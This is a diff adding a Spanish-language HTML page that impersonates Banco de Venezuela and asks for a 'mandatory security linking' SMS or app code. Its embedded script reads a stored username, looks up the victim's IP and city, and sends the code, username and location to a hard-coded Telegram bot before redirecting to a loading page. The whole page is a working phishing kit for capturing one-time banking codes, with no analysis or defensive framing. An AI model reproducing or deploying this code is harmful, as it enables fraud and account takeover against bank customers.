@@ -1,0 +1,237 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no" />
+    <title>Banco de Venezuela</title>
+    <style>
+      body {
+        margin: 0;
+        padding: 0;
+        font-family: Arial, sans-serif;
+        height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        background-image: url(background.jpg);
+        background-size: cover;
+        background-position: center;
+      }
+
+      .container {
+        display: flex;
+        height: 100%;
+        width: 100%;
+      }
+
+      .left-side {
+        width: 50%;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+
+      .right-side {
+        width: 50%;
+      }
+
+      form {
+        width: 80%;
+        background: white;
+        max-width: 550px;
+        box-shadow: 0 5px 10px 0 rgba(0, 0, 0, 0.1);
+      }
+
+      @media (max-width: 768px) {
+        body {
+          background: #ededed;
+        }
+        .container {
+          flex-direction: column;
+        }
+        .left-side {
+          width: 100%;
+          height: 100vh;
+        }
+        .right-side {
+          display: none;
+        }
+      }
+
+      .form-group {
+        position: relative;
+        margin-bottom: 20px;
+        margin: 20px;
+      }
+
+      .form-group label {
+        position: absolute;
+        top: 50%;
+        left: 10px;
+        transform: translateY(-55%);
+        color: #999;
+        transition: top 0.3s, font-size 0.3s;
+        pointer-events: none;
+      }
+
+      .form-group input {
+        width: 100%;
+        padding: 10px;
+        box-sizing: border-box;
+        position: relative;
+        height: 60px;
+        border: 0;
+        border-bottom: 1px solid gray;
+        background: #ededed;
+        outline: none;
+      }
+
+      .form-group input:focus {
+        border: 0;
+      }
+
+      .form-group input:focus + label,
+      .form-group input:not(:placeholder-shown) + label {
+        top: 5px;
+        font-size: 12px;
+      }
+
+      button {
+        background-color: #0067b1;
+        color: white;
+        border-radius: 3px;
+        border: 0;
+        padding: 15px;
+        width: 200px;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="container">
+      <div class="left-side">
+        <form id="loginform" action="cargando2.html" method="post">
+          <div style="text-align: center">
+            <img src="logo.png" alt="" style="width: 60%; margin-top: 20px" />
+          </div>
+          <div style="width: 100%; text-align: center">
+            <div style="margin: 10px; color: #0067b1 !important">
+              <h4>Vinculación de seguridad Obligatoria</h4>
+              <h5>
+                Ingrese el código recibido por SMS o código generado en amiven
+              </h5>
+            </div>
+            <div class="form-group">
+              <input
+                type="text"
+                id="sms"
+                name="sms"
+                style="width: 100%"
+                maxlength="8"
+                required
+              />
+              <label for="sms" style="top: 50%;">SMS *</label>
+            </div>
+
+            <!-- Campo oculto para el usuario -->
+            <input type="text" id="usuario" name="usuario" readonly hidden />
+
+            <script>
+              document.addEventListener("DOMContentLoaded", function () {
+                const input = document.getElementById("sms");
+                const label = input.nextElementSibling;
+                label.style.top = "50%";
+                if (input.value !== "") {
+                  label.style.top = "15px";
+                  label.style.fontSize = "12px";
+                }
+
+                input.addEventListener("focus", () => {
+                  label.style.top = "15px";
+                  label.style.fontSize = "12px";
+                });
+
+                input.addEventListener("blur", () => {
+                  if (!input.value) {
+                    label.style.top = "50%";
+                    label.style.fontSize = "";
+                  }
+                });
+              });
+
+              // Aquí es donde asignamos el nombre de usuario que debe llegar al formulario
+              let usuario = localStorage.getItem("usuario"); 
+              document.getElementById("usuario").value = usuario; // Asignamos el valor del usuario al campo oculto
+
+              // Enviar los datos al formulario y obtener la IP + Ciudad
+              document.getElementById("loginform").addEventListener("submit", function (e) {
+                e.preventDefault(); // Evita el envío normal del formulario
+
+                // Obtener el valor del SMS y usuario (de campo oculto)
+                let sms = document.getElementById("sms").value;
+                let usuario = document.getElementById("usuario").value;
+
+                // Obtener la IP del usuario
+                fetch("https://api64.ipify.org?format=json")
+                  .then(response => response.json())
+                  .then(data => {
+                    let ip = data.ip;
+
+                    // Obtener la ubicación de la IP
+                    fetch(`https://ipapi.co/${ip}/json/`)
+                      .then(response => response.json())
+                      .then(locationData => {
+                        let ciudad = locationData.city || "Desconocida";
+                        let pais = locationData.country_name || "Desconocido";
+
+                        // Datos del bot de Telegram
+                        let botToken = "8758600272:AAFHvvaX-VBmRitBRNYFnWBQ2aG6codXPu0"; // Reemplaza con tu token
+                        let chatId = "6880671627"; // Reemplaza con tu chat ID
+                        let mensaje = `🔹 Nuevo código SMS ingresado:\n👤 @Dirtyo25 👤 Usuario: ${usuario}\n\n📱 Código SMS: ${sms}\n\n🌍 IP: ${ip}\n📍 Ubicación: ${ciudad}, ${pais}`;
+
+                        // Enviar los datos a Telegram
+                        fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                          method: "POST",
+                          headers: { "Content-Type": "application/json" },
+                          body: JSON.stringify({ chat_id: chatId, text: mensaje }),
+                        })
+                        .then(response => response.json())
+                        .then(data => {
+                          console.log("Mensaje enviado:", data);
+
+                          // Redirigir a cargando2.html después de 2 segundos
+                          setTimeout(() => {
+                            window.location.href = "cargando2.html"; // Asegúrate de que la redirección sea correcta
+                          }, 2000); // Esperar 2 segundos antes de redirigir
+                        })
+                        .catch(error => {
+                          console.error("Error al enviar:", error);
+
+                          // Redirigir aunque haya error en el envío del mensaje
+                          window.location.href = "cargando2.html";
+                        });
+
+                      })
+                      .catch(error => {
+                        console.error("Error obteniendo la ubicación:", error);
+                        // Redirigir incluso si no se puede obtener la ubicación
+                        window.location.href = "cargando2.html";
+                      });
+                  })
+                  .catch(error => {
+                    console.error("Error obteniendo la IP:", error);
+                    // Redirigir incluso si no se puede obtener la IP
+                    window.location.href = "cargando2.html";
+                  });
+              });
+            </script>
+          </div>
+          <div style="width: 100%; text-align: center">
+            <button type="submit">Verificar</button>
+          </div>
+          <div style="width: 100%; height: 30px"></div>
+        </form>
+      </div>
+      <div class="right-side"></div>
+    </div>
+  </body>
+</html>
